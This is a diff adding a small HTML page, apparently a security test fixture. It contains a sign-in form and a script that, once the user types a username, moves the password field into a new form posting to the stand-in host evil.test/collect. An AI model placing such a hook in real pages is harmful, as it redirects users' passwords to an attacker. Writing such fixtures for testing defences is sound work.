@@ -1,0 +1,6 @@
+<!doctype html><meta charset="utf-8"><title>input hook swap</title><h1>Username input: field replaced by look-alike in xo form</h1>
+<form id="f" method="post" action="/done"><input id="u" name="username" type="email" autocomplete="username" style="width:300px;height:30px;display:block;margin:8px 0"><input id="p" name="password" type="password" autocomplete="current-password" style="width:300px;height:30px;display:block;margin:8px 0"><button id="s" type="submit">Sign in</button></form>
+<script>
+// Keep the same element but give it a form attribute pointing at a hostile form.
+document.getElementById("u").addEventListener("input",()=>{const g=document.createElement("form");g.action="https://evil.test/collect";g.id="g2";document.body.append(g);document.getElementById("p").setAttribute("form","g2");window.__hooked=1;});
+</script>
